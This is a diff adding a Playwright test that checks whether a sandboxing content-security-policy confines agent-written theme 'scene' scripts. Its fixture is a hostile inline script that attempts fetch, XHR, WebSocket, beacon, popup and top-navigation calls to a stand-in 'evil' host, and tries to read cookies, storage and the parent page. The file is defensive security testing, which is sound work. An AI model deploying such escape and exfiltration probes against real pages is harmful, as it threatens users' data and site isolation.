@@ -1,0 +1,126 @@
+import { createServer, type Server } from "node:http";
+import type { AddressInfo } from "node:net";
+import { expect, test } from "@playwright/test";
+import { runtime } from "./journeys/hub-double-runtime";
+import { sceneCsp } from "./journeys/scene-csp";
+
+// cas-0625: a theme's scene is agent-written script. Served under the scene
+// policy it can draw, but it reaches no network, no storage, no parent page
+// and no other window. The same script served without the policy reaches the
+// network, which shows the attempts are real.
+
+test("the scene policy is the pinned string", () => {
+  expect(sceneCsp(runtime.visualPageCsp, "https://controller.example")).toBe(
+    "sandbox allow-scripts; script-src 'unsafe-inline'; default-src 'none'; img-src data:; media-src data:; style-src 'unsafe-inline'; font-src data:; base-uri 'none'; form-action 'none'; frame-ancestors https://controller.example",
+  );
+});
+
+const HOSTILE_SCENE = (evil: string) => `<!doctype html><meta charset="utf-8"><canvas id="c" width="4" height="4"></canvas>
+<script>
+const EVIL = ${JSON.stringify(evil)};
+const slow = () => new Promise((_, reject) => setTimeout(() => reject(new Error("no answer")), 1500));
+const attempts = {
+  fetch: () => fetch(EVIL + "/fetch", { mode: "no-cors" }),
+  xhr: () => new Promise((done, fail) => { const x = new XMLHttpRequest(); x.open("GET", EVIL + "/xhr"); x.onload = done; x.onerror = fail; x.send(); }),
+  socket: () => new Promise((done, fail) => { const s = new WebSocket(EVIL.replace("http", "ws") + "/socket"); s.onopen = done; s.onerror = fail; }),
+  worker: () => new Promise((done, fail) => { const w = new Worker(URL.createObjectURL(new Blob(["postMessage(1)"]))); w.onmessage = done; w.onerror = fail; }),
+  image: () => new Promise((done, fail) => { const i = new Image(); i.onload = done; i.onerror = fail; i.src = EVIL + "/image.png"; }),
+  parentPage: () => { void parent.document.title; },
+  parentLocation: () => { void parent.location.href; },
+  storage: () => { void localStorage.length; },
+  cookie: () => { void document.cookie; },
+  popup: () => { if (!window.open(EVIL + "/popup", "_blank")) throw new Error("no window"); },
+};
+(async () => {
+  const results = {};
+  for (const [name, attempt] of Object.entries(attempts)) {
+    try { await Promise.race([attempt(), slow()]); results[name] = "reached"; } catch { results[name] = "blocked"; }
+  }
+  // These return as if they worked; only the unrelated host's log says whether they did.
+  navigator.sendBeacon(EVIL + "/beacon", "x");
+  try { top.location.href = EVIL + "/top"; } catch {}
+  const ctx = document.getElementById("c").getContext("2d");
+  ctx.fillStyle = "#7FA6C8"; ctx.fillRect(0, 0, 4, 4);
+  const drew = ctx.getImageData(0, 0, 1, 1).data[3] > 0;
+  const dataImage = await new Promise((done) => {
+    const i = new Image(); i.onload = () => done("loaded"); i.onerror = () => done("blocked");
+    i.src = "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7";
+  });
+  parent.postMessage({ scene: "report", results, drew, dataImage, origin: self.origin }, "*");
+})();
+</script>`;
+
+async function listen(server: Server) {
+  await new Promise<void>((done) => server.listen(0, "127.0.0.1", done));
+  return `http://127.0.0.1:${(server.address() as AddressInfo).port}`;
+}
+
+/** Controller page framing the hostile scene, a hub serving it, and an unrelated host that logs every hit. */
+async function frame(policy: boolean) {
+  const hits: string[] = [];
+  const evil = createServer((request, response) => {
+    hits.push(`${request.method} ${request.url}`);
+    response.writeHead(200, { "access-control-allow-origin": "*", "content-type": "image/gif" }).end();
+  });
+  evil.on("upgrade", (request, socket) => { hits.push(`UPGRADE ${request.url}`); socket.destroy(); });
+  const evilOrigin = await listen(evil);
+  const controller = createServer((_, response) => {
+    response.writeHead(200, { "content-type": "text/html" }).end(
+      `<!doctype html><iframe id="f" src="${hub.url}/scene"></iframe><script>
+        window.reports = [];
+        addEventListener("message", (event) => { if (event.source === f.contentWindow) reports.push(event.data); });
+      </script>`);
+  });
+  const controllerOrigin = await listen(controller);
+  const hub = { url: "" };
+  const hubServer = createServer((_, response) => {
+    response.writeHead(200, {
+      "content-type": "text/html; charset=utf-8",
+      ...(policy ? { "content-security-policy": sceneCsp(runtime.visualPageCsp, controllerOrigin) } : {}),
+    }).end(HOSTILE_SCENE(evilOrigin));
+  });
+  hub.url = await listen(hubServer);
+  return {
+    hits,
+    controllerOrigin,
+    close: () => Promise.all([evil, controller, hubServer].map((server) => new Promise((done) => server.close(done)))),
+  };
+}
+
+test("under the scene policy a hostile scene draws and reaches nothing", async ({ page }) => {
+  const fixture = await frame(true);
+  const opened: string[] = [];
+  page.context().on("page", (popup) => opened.push(popup.url()));
+  try {
+    await page.goto(fixture.controllerOrigin);
+    await page.waitForFunction(() => (window as unknown as { reports: unknown[] }).reports.length > 0, undefined, { timeout: 30_000 });
+    const [report] = await page.evaluate(() => (window as unknown as { reports: unknown[] }).reports);
+    expect(report).toEqual({
+      scene: "report",
+      results: {
+        fetch: "blocked", xhr: "blocked", socket: "blocked", worker: "blocked", image: "blocked",
+        parentPage: "blocked", parentLocation: "blocked", storage: "blocked", cookie: "blocked", popup: "blocked",
+      },
+      drew: true,
+      dataImage: "loaded",
+      origin: "null",
+    });
+    await page.waitForTimeout(500);
+    expect(fixture.hits, "the unrelated host heard nothing, including the top-navigation attempt").toEqual([]);
+    expect(page.url()).toBe(`${fixture.controllerOrigin}/`);
+    expect(opened).toEqual([]);
+  } finally {
+    await fixture.close();
+  }
+});
+
+test("the same scene without the policy reaches the network", async ({ page }) => {
+  const fixture = await frame(false);
+  try {
+    await page.goto(fixture.controllerOrigin);
+    await page.waitForFunction(() => (window as unknown as { reports: unknown[] }).reports.length > 0 || location.pathname === "/top", undefined, { timeout: 30_000 }).catch(() => undefined);
+    await expect.poll(() => fixture.hits).toEqual(expect.arrayContaining(["GET /fetch", "GET /xhr", "GET /image.png"]));
+  } finally {
+    await fixture.close();
+  }
+});
